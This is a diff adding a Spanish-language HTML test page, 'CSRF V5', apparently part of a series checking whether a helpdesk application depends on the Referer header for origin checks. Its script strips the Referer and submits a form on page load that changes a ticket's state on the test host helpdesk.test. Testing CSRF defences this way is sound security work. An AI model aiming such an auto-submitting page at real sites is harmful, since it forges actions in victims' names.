@@ -1,0 +1,40 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="referrer" content="no-referrer">
+<title>CSRF V5 - Formulario sin Referer</title>
+</head>
+<body>
+<h1>V5: Formulario POST sin cabecera Referer</h1>
+<p>
+  Igual que V1, pero suprime el envío de la cabecera <code>Referer</code>
+  mediante <code>&lt;meta name="referrer" content="no-referrer"&gt;</code> y
+  el atributo <code>referrerpolicy="no-referrer"</code> en el propio
+  formulario. El objetivo es comprobar si la aplicación usa la cabecera
+  <code>Referer</code> como parte de alguna comprobación de origen: si lo
+  hace, la ausencia de Referer podría comportarse distinto a su presencia
+  con un valor cruzado; si no la usa (y en su lugar usa Origin y/o
+  Sec-Fetch-Site), este vector no cambia el resultado respecto a V1.
+</p>
+<p id="info"></p>
+<form id="f" method="post" action="" referrerpolicy="no-referrer">
+  <input type="hidden" name="estado" id="campo-estado" value="">
+</form>
+<script>
+  (function () {
+    var qs = new URLSearchParams(window.location.search);
+    var id = (qs.get("id") || "2").replace(/[^0-9]/g, "") || "2";
+    var estadoRaw = qs.get("estado") || "cerrado";
+    var estado = (estadoRaw === "abierto") ? "abierto" : "cerrado";
+    var form = document.getElementById("f");
+    form.action = "https://helpdesk.test:8443/tickets/" + id + "/estado/";
+    document.getElementById("campo-estado").value = estado;
+    document.getElementById("info").textContent =
+      "Objetivo: ticket id=" + id + " -> estado=" + estado +
+      " en " + form.action + " (sin Referer)";
+    form.submit();
+  })();
+</script>
+</body>
+</html>
